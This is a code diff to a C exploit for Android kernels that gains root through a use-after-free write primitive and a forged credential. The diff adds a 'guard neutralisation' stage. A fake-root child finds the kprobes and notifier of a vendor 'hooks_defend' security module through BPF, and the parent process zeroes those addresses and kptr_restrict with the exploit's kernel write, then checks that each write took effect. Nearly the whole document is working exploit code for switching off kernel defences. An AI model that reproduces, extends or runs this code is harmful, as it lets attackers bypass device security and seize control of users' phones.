@@ -71,6 +71,7 @@
 #include "support/cpu_facts.h"
 #include "support/cpu_pin.h"
 #include "vrko/vrko_tag.h"
+#include "guard/hooks_defend.h"
 
 #define TR "/sys/kernel/tracing"
 /* The compiled victim preference, used only when the platform exposes no
@@ -124,6 +125,13 @@ static unsigned g_trigger = TRIGGER_KILLABLE;
 /* selinux_state field bytes (profile overrides; release defaults). */
 static unsigned g_selinux_enforcing_off = 0;
 static unsigned g_selinux_initialized_off = 2;
+/* Offset-free vivo hooks_defend neutralisation (--guard-neutralise): the
+ * fake-root child discovers the guard's kprobes/notifier through BTF+BPF and
+ * asks the shell-domain parent to plant the zero writes over the existing
+ * stage_write primitive. */
+static int g_guard_neutralise = 0;
+static int g_guard_neutralise_auto = 0;
+static int g_guard_neutralise_tp = 0;
 
 #define STATIC_TIMER_SITE (g_kbuild->static_timer_site)
 #define TIMER_SITE_LOW21 (g_kbuild->timer_site_low21)
@@ -133,6 +141,8 @@ static unsigned g_selinux_initialized_off = 2;
 #define PANIC_ON_WARN_STATIC (g_kbuild->panic_on_warn)
 /* kernel.symbols.sig_enforce resolved VA; 0 = absent (skip W1s). */
 static unsigned long long g_sig_enforce;
+/* kernel.symbols.kptr_restrict resolved link-time VA; 0 = absent. */
+static unsigned long long g_kptr_restrict;
 #define SIG_ENFORCE_STATIC (g_sig_enforce)
 #define ROOT_USER_STATIC (g_kbuild->root_user)
 #define INIT_USER_NS_STATIC (g_kbuild->init_user_ns)
@@ -204,6 +214,34 @@ struct child_report
     int uid, euid;
     int setuid_ret, setuid_errno;
     int ruid, reuid, rsuid;
+};
+
+/* Guard neutralisation handshake after the fake cred is verified: the child
+ * discovers the offset-free target list through BTF+BPF and sends it to the
+ * parent over the existing st_fd/go_fd pipes; the parent is the only process
+ * with the stage_write UAF primitive. */
+#define HD_MSG_MAGIC 0x48444e53u
+enum {
+    HD_MSG_PLAN = 1,
+    HD_MSG_RETRY = 2,
+    HD_MSG_DONE = 3,
+    HD_MSG_ACK = 4,
+    HD_MSG_FAIL = 5,
+    HD_MSG_SKIP = 6,
+    HD_MSG_NEED_KPTR = 7,
+};
+struct hd_msg_hdr
+{
+    uint32_t magic, kind, count;
+};
+struct hd_msg_target
+{
+    uint64_t addr;
+    char what[HD_WHAT_LEN];
+};
+struct hd_ack_msg
+{
+    uint32_t magic, kind, count;
 };
 
 static _Atomic int g_go, g_stop, g_locker_started;
@@ -6454,7 +6492,7 @@ static unsigned long long leak_cred(unsigned char *raw,
                 _exit(126);
             {
                 const char *cmode = shell_mode ? "shell" : (g_fake_stage ? "fake" : "verify");
-                char *av[9];
+                char *av[12];
                 char warg[16] = "";
                 int n = 0;
                 char *const ep[] = {(char *)"PATH=/system/bin:/system/xbin", NULL};
@@ -6464,6 +6502,19 @@ static unsigned long long leak_cred(unsigned char *raw,
                 {
                     av[n++] = (char *)"--profile";
                     av[n++] = (char *)g_profile_path;
+                }
+                if (g_guard_neutralise)
+                {
+                    if (g_guard_neutralise_auto)
+                        av[n++] = (char *)(g_guard_neutralise_tp
+                                               ? "--guard-neutralise-tp=auto"
+                                               : "--guard-neutralise=auto");
+                    else
+                    {
+                        av[n++] = (char *)"--guard-neutralise";
+                        if (g_guard_neutralise_tp)
+                            av[n++] = (char *)"--guard-neutralise-tp";
+                    }
                 }
                 av[n++] = (char *)"wait";
                 av[n++] = (char *)cmode;
@@ -6582,6 +6633,329 @@ static unsigned long long leak_cred(unsigned char *raw,
     return 0;
 }
 
+/* --- guard neutralisation handshake ------------------------------------- */
+
+static void guard_hd_log(void *opaque, const char *line)
+{
+    (void)opaque;
+    logf("[guard] %s\n", line);
+}
+
+static int guard_pipe_write_all(int fd, const void *buf, size_t len)
+{
+    const unsigned char *p = (const unsigned char *)buf;
+
+    while (len) {
+        ssize_t n = write(fd, p, len);
+
+        if (n < 0) {
+            if (errno == EINTR)
+                continue;
+            return -1;
+        }
+        if (n == 0)
+            return -1;
+        p += (size_t)n;
+        len -= (size_t)n;
+    }
+    return 0;
+}
+
+static int guard_pipe_read_all(int fd, void *buf, size_t len)
+{
+    unsigned char *p = (unsigned char *)buf;
+
+    while (len) {
+        ssize_t n = read(fd, p, len);
+
+        if (n < 0) {
+            if (errno == EINTR)
+                continue;
+            return -1;
+        }
+        if (n == 0)
+            return -1;
+        p += (size_t)n;
+        len -= (size_t)n;
+    }
+    return 0;
+}
+
+static int guard_send_msg(int fd, uint32_t kind,
+                          const struct hd_targets *t, const int *need, int nneed)
+{
+    struct hd_msg_hdr h;
+    int i, sent = 0;
+
+    h.magic = HD_MSG_MAGIC;
+    h.kind = kind;
+    h.count = (uint32_t)nneed;
+    if (guard_pipe_write_all(fd, &h, sizeof h) != 0)
+        return -1;
+    for (i = 0; t && i < t->count && sent < nneed; i++) {
+        struct hd_msg_target m;
+
+        if (need && !need[i])
+            continue;
+        memset(&m, 0, sizeof m);
+        m.addr = t->v[i].addr;
+        snprintf(m.what, sizeof m.what, "%s", t->v[i].what);
+        if (guard_pipe_write_all(fd, &m, sizeof m) != 0)
+            return -1;
+        sent++;
+    }
+    return sent == nneed ? 0 : -1;
+}
+
+static int guard_wait_ack(int fd)
+{
+    struct hd_ack_msg a;
+
+    if (guard_pipe_read_all(fd, &a, sizeof a) != 0)
+        return -1;
+    if (a.magic != HD_MSG_MAGIC || a.kind != HD_MSG_ACK)
+        return -1;
+    return a.count == 0 ? 0 : -1;
+}
+
+/* Child side (fake-root, full caps, SELinux permissive): discover the guard
+ * targets and drive the parent's zero writes, verifying each landed zero via
+ * the same BPF read-back. */
+static int guard_child_stage(int st_fd, int go_fd)
+{
+    struct hd_ctx ctx;
+    struct hd_targets targets;
+    char err[HD_ERR_LEN];
+    unsigned options = g_guard_neutralise_tp ? HD_OPT_TRACEPOINT_SYS_EXIT
+                                             : HD_OPT_NONE;
+    int need[HD_MAX_TARGETS];
+    int i, round, bad;
+
+    memset(&ctx, 0, sizeof ctx);
+    ctx.map_fd = -1;
+    ctx.prog_fd = -1;
+    if (hd_open(&ctx, err, sizeof err) != 0) {
+        logf("[-] guard: open failed: %s\n", err);
+        (void)guard_send_msg(st_fd, HD_MSG_FAIL, NULL, NULL, 0);
+        return -1;
+    }
+    hd_set_log(&ctx, guard_hd_log, NULL);
+    /* The fake-root child is full-cap/permissive, but bpf_kallsyms_lookup_name
+     * still requires kptr_restrict <= 1 (CAP_SYSLOG satisfies case 1, case 2
+     * rejects everyone).  Try the lookup; on -EPERM ask the parent to zero the
+     * optional kernel.symbols.kptr_restrict target and retry immediately. */
+    {
+        int lookup_rc = -1;
+        int attempt;
+
+        for (attempt = 0; attempt < 3; attempt++) {
+            uint64_t probe_addr = 0;
+
+            lookup_rc = hd_lookup(&ctx, "modules", &probe_addr);
+            if (lookup_rc == 0)
+                break;
+            if (lookup_rc == -EPERM) {
+                struct hd_msg_hdr h = {HD_MSG_MAGIC, HD_MSG_NEED_KPTR, 0};
+
+                logf("[!] guard: bpf kallsyms lookup blocked (attempt %d, "
+                     "rc=%d); requesting kptr_restrict clear\n", attempt + 1,
+                     lookup_rc);
+                if (guard_pipe_write_all(st_fd, &h, sizeof h) != 0 ||
+                    guard_wait_ack(go_fd) != 0) {
+                    logf("[-] guard: parent could not clear kptr_restrict "
+                         "(profile needs kernel.symbols.kptr_restrict)\n");
+                    hd_close(&ctx);
+                    return -1;
+                }
+                continue;
+            }
+            break;
+        }
+        if (lookup_rc != 0) {
+            logf("[-] guard: kallsyms modules lookup failed rc=%d\n", lookup_rc);
+            hd_close(&ctx);
+            return -1;
+        }
+    }
+    if (hd_discover(&ctx, "hooks_defend", options, &targets, err,
+                    sizeof err) != 0) {
+        logf("[-] guard: discover failed: %s\n", err);
+        (void)guard_send_msg(st_fd, HD_MSG_FAIL, NULL, NULL, 0);
+        hd_close(&ctx);
+        return -1;
+    }
+    logf("[+] guard: plan %d target(s) kprobes=%d retprobes=%d notifier=%d "
+         "tp=%d\n", targets.count, targets.guard_kprobes,
+         targets.guard_retprobes, targets.guard_notifiers, targets.tracepoints);
+    for (i = 0; i < targets.count; i++)
+        logf("[+] guard: target[%d] %s @ %#llx\n", i, targets.v[i].what,
+             (unsigned long long)targets.v[i].addr);
+
+    for (i = 0; i < targets.count; i++)
+        need[i] = 1;
+    for (round = 0; round < 3; round++) {
+        int nneed = 0;
+        uint32_t kind = round ? HD_MSG_RETRY : HD_MSG_PLAN;
+
+        for (i = 0; i < targets.count; i++)
+            if (need[i])
+                nneed++;
+        if (!nneed)
+            break;
+        if (guard_send_msg(st_fd, kind, &targets, need, nneed) != 0 ||
+            guard_wait_ack(go_fd) != 0) {
+            logf("[-] guard: handshake transport failed (round %d)\n", round);
+            hd_close(&ctx);
+            return -1;
+        }
+        bad = 0;
+        for (i = 0; i < targets.count; i++) {
+            uint64_t v = 0;
+            int rc = hd_read64(&ctx, targets.v[i].addr, &v);
+
+            if (rc != 0 || v != 0) {
+                need[i] = 1;
+                bad++;
+                logf("[!] guard: verify round=%d FAIL [%d] %s @ %#llx "
+                     "rc=%d val=%#llx\n", round, i, targets.v[i].what,
+                     (unsigned long long)targets.v[i].addr, rc,
+                     (unsigned long long)v);
+            } else {
+                need[i] = 0;
+                logf("[+] guard: verify round=%d ok   [%d] %s @ %#llx\n",
+                     round, i, targets.v[i].what,
+                     (unsigned long long)targets.v[i].addr);
+            }
+        }
+        if (!bad) {
+            logf("[+] guard: neutralised %d/%d target(s) verified zero\n",
+                 targets.count, targets.count);
+            break;
+        }
+    }
+    for (bad = 0, i = 0; i < targets.count; i++)
+        if (need[i])
+            bad++;
+    {
+        struct hd_msg_hdr h = {HD_MSG_MAGIC, HD_MSG_DONE, (uint32_t)bad};
+
+        if (guard_pipe_write_all(st_fd, &h, sizeof h) != 0 ||
+            guard_wait_ack(go_fd) != 0) {
+            logf("[-] guard: done handshake failed\n");
+            hd_close(&ctx);
+            return -1;
+        }
+    }
+    hd_close(&ctx);
+    return bad ? -1 : 0;
+}
+
+/* Parent side (shell domain, owner of stage_write): plant the targets the
+ * child posts, then acknowledge so the child can read them back. */
+static int guard_parent_handshake(int st_fd, int go_fd, unsigned char *raw)
+{
+    struct hd_msg_hdr h;
+    struct hd_msg_target ents[HD_MAX_TARGETS];
+    struct hd_ack_msg ack;
+
+    for (;;) {
+        uint32_t i;
+
+        if (guard_pipe_read_all(st_fd, &h, sizeof h) != 0) {
+            logf("[-] guard: parent read header failed\n");
+            return -1;
+        }
+        if (h.magic != HD_MSG_MAGIC || h.count > HD_MAX_TARGETS) {
+            logf("[-] guard: bad message magic=%#x kind=%u count=%u\n",
+                 h.magic, h.kind, h.count);
+            return -1;
+        }
+        if (h.kind == HD_MSG_FAIL) {
+            logf("[-] guard: child reported discovery/open failure\n");
+            return -1;
+        }
+        if (h.kind == HD_MSG_SKIP) {
+            logf("[+] guard: child skipped neutralisation (unarmed/absent)\n");
+            ack.magic = HD_MSG_MAGIC;
+            ack.kind = HD_MSG_ACK;
+            ack.count = 0;
+            if (guard_pipe_write_all(go_fd, &ack, sizeof ack) != 0) {
+                logf("[-] guard: parent skip ack failed\n");
+                return -1;
+            }
+            return 0;
+        }
+        if (h.kind == HD_MSG_NEED_KPTR) {
+            ack.magic = HD_MSG_MAGIC;
+            ack.kind = HD_MSG_ACK;
+            ack.count = 0;
+            if (!g_kptr_restrict) {
+                logf("[-] guard: child needs kptr_restrict cleared but the "
+                     "profile lacks kernel.symbols.kptr_restrict\n");
+                ack.count = 1;
+            } else if (!g_slide) {
+                logf("[-] guard: no KASLR slide for the kptr_restrict target\n");
+                ack.count = 2;
+            } else {
+                unsigned long long target = g_kptr_restrict + g_slide;
+
+                logf("[+] guard: kptr_restrict target=%#llx\n", target);
+                if (stage_write(target, 0, "kptr_restrict", raw, NULL, NULL,
+                                NULL) != 0) {
+                    logf("[!] guard: kptr_restrict write exhausted retries\n");
+                    ack.count = 2;
+                } else {
+                    logf("[+] guard: kptr_restrict cleared\n");
+                }
+            }
+            if (guard_pipe_write_all(go_fd, &ack, sizeof ack) != 0) {
+                logf("[-] guard: parent kptr ack failed\n");
+                return -1;
+            }
+            continue;
+        }
+        if (h.kind == HD_MSG_PLAN || h.kind == HD_MSG_RETRY) {
+            if (h.count &&
+                guard_pipe_read_all(st_fd, ents,
+                                    (size_t)h.count * sizeof ents[0]) != 0) {
+                logf("[-] guard: parent read targets failed\n");
+                return -1;
+            }
+            logf("[+] guard: parent planting %u target(s) kind=%s\n", h.count,
+                 h.kind == HD_MSG_PLAN ? "plan" : "retry");
+            for (i = 0; i < h.count; i++) {
+                logf("[+] guard: plant [%u] %s @ %#llx\n", i, ents[i].what,
+                     (unsigned long long)ents[i].addr);
+                if (stage_write(ents[i].addr, 0, ents[i].what, raw, NULL,
+                                NULL, NULL) != 0)
+                    logf("[!] guard: plant %s @ %#llx exhausted retries\n",
+                         ents[i].what, (unsigned long long)ents[i].addr);
+            }
+            ack.magic = HD_MSG_MAGIC;
+            ack.kind = HD_MSG_ACK;
+            ack.count = 0;
+            if (guard_pipe_write_all(go_fd, &ack, sizeof ack) != 0) {
+                logf("[-] guard: parent ack failed\n");
+                return -1;
+            }
+            continue;
+        }
+        if (h.kind == HD_MSG_DONE) {
+            logf("[+] guard: child done bad=%u\n", h.count);
+            ack.magic = HD_MSG_MAGIC;
+            ack.kind = HD_MSG_ACK;
+            ack.count = 0;
+            if (guard_pipe_write_all(go_fd, &ack, sizeof ack) != 0) {
+                logf("[-] guard: parent final ack failed\n");
+                return -1;
+            }
+            return h.count ? -1 : 0;
+        }
+        logf("[-] guard: unknown message kind %u\n", h.kind);
+        return -1;
+    }
+}
+
 static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
 {
     struct child_report rep;
@@ -6677,13 +7051,54 @@ static int wait_child_main(const char *mode, int wake_fd, int start_cpu)
                 _exit(131);
             round++;
         }
-        close(3);
         if (rep.uid != 0)
         {
+            close(3);
+            close(4);
             logf("[-] child uid is not 0 after %d round(s): cred write did "
                  "not land\n", round + 1);
             _exit(3);
         }
+        if (g_guard_neutralise)
+        {
+            int do_handshake = 1;
+
+            if (g_guard_neutralise_auto)
+            {
+                char why[160] = "";
+                int en = hd_auto_enable("hooks_defend", why, sizeof why);
+
+                logf("[+] guard child auto: enable=%d reason=%s\n", en, why);
+                if (!en)
+                {
+                    struct hd_msg_hdr h = {HD_MSG_MAGIC, HD_MSG_SKIP, 0};
+
+                    logf("[+] guard: auto skipped (unarmed/absent); continuing\n");
+                    if (guard_pipe_write_all(4, &h, sizeof h) != 0 ||
+                        guard_wait_ack(3) != 0)
+                    {
+                        logf("[-] guard: auto skip handshake failed\n");
+                        close(3);
+                        close(4);
+                        _exit(5);
+                    }
+                    do_handshake = 0;
+                }
+            }
+            if (do_handshake)
+            {
+                logf("[+] guard: child handshake start\n");
+                if (guard_child_stage(4, 3) != 0)
+                {
+                    logf("[-] guard: neutralisation failed; not running worker\n");
+                    close(3);
+                    close(4);
+                    _exit(5);
+                }
+                logf("[+] guard: neutralisation complete; continuing\n");
+            }
+        }
+        close(3);
         close(4);
         {
             char *const envp[] = {
@@ -7088,6 +7503,80 @@ int main(int argc, char **argv)
             argi++;
             continue;
         }
+        if (!strcmp(argv[argi], "--guard-neutralise"))
+        {
+            g_guard_neutralise = 1;
+            g_guard_neutralise_auto = 0;
+            argi++;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--guard-neutralise=", 19))
+        {
+            const char *m = argv[argi] + 19;
+
+            if (!strcmp(m, "on") || !strcmp(m, "1"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 0;
+            }
+            else if (!strcmp(m, "off") || !strcmp(m, "0"))
+            {
+                g_guard_neutralise = 0;
+                g_guard_neutralise_auto = 0;
+            }
+            else if (!strcmp(m, "auto"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 1;
+            }
+            else
+            {
+                fprintf(stderr, "[-] --guard-neutralise expects auto|on|off "
+                        "(got %s)\n", m);
+                return 1;
+            }
+            argi++;
+            continue;
+        }
+        if (!strcmp(argv[argi], "--guard-neutralise-tp"))
+        {
+            g_guard_neutralise = 1;
+            g_guard_neutralise_auto = 0;
+            g_guard_neutralise_tp = 1;
+            argi++;
+            continue;
+        }
+        if (!strncmp(argv[argi], "--guard-neutralise-tp=", 22))
+        {
+            const char *m = argv[argi] + 22;
+
+            if (!strcmp(m, "auto"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 1;
+                g_guard_neutralise_tp = 1;
+            }
+            else if (!strcmp(m, "on") || !strcmp(m, "1"))
+            {
+                g_guard_neutralise = 1;
+                g_guard_neutralise_auto = 0;
+                g_guard_neutralise_tp = 1;
+            }
+            else if (!strcmp(m, "off") || !strcmp(m, "0"))
+            {
+                g_guard_neutralise = 0;
+                g_guard_neutralise_auto = 0;
+                g_guard_neutralise_tp = 0;
+            }
+            else
+            {
+                fprintf(stderr, "[-] --guard-neutralise-tp expects "
+                        "auto|on|off (got %s)\n", m);
+                return 1;
+            }
+            argi++;
+            continue;
+        }
         if (!strcmp(argv[argi], "--verdict-stderr"))
         {
             verdict_stderr = 1;
@@ -7169,6 +7658,7 @@ int main(int argc, char **argv)
         g_selinux_enforcing_off = profile.selinux_enforcing_off;
         g_selinux_initialized_off = profile.selinux_initialized_off;
         g_sig_enforce = profile.sig_enforce;
+        g_kptr_restrict = profile.kptr_restrict;
     }
     else
     {
@@ -7219,6 +7709,31 @@ int main(int argc, char **argv)
         g_fake_stage = 1;
     if (!strcmp(mode, "kdp"))
         g_kdp_stage = 1;
+
+    /* --guard-neutralise=auto resolves once in the parent (the shell-domain
+     * process that can read /proc/modules and the guard's sysfs attributes);
+     * the child inherits the resolved on/off flag via argv. */
+    if (g_guard_neutralise_auto)
+    {
+        char why[160] = "";
+        int en = hd_auto_enable("hooks_defend", why, sizeof why);
+
+        logf("[+] guard neutralise auto: %s enable=%d reason=%s\n",
+             mode, en, why);
+        if (en)
+        {
+            /* Keep auto=1 so the fake-root child re-checks the attributes
+             * with full capabilities/permissive SELinux before doing any
+             * discovery; a shell can often see the module but not its attr
+             * files (DAC/SELinux). */
+            g_guard_neutralise = 1;
+        }
+        else
+        {
+            g_guard_neutralise = 0;
+            g_guard_neutralise_auto = 0;
+        }
+    }
 
     if (have_profile)
     {
@@ -7558,6 +8073,14 @@ int main(int argc, char **argv)
             if (write(go_fd, "A", 1) != 1)
                 break;
             round++;
+        }
+        if (g_guard_neutralise)
+        {
+            logf("[+] guard: parent handshake start\n");
+            if (guard_parent_handshake(st_fd, go_fd, raw) != 0)
+                logf("[-] guard: parent handshake failed (continuing to wait)\n");
+            else
+                logf("[+] guard: parent handshake complete\n");
         }
         close(go_fd);
         close(st_fd);
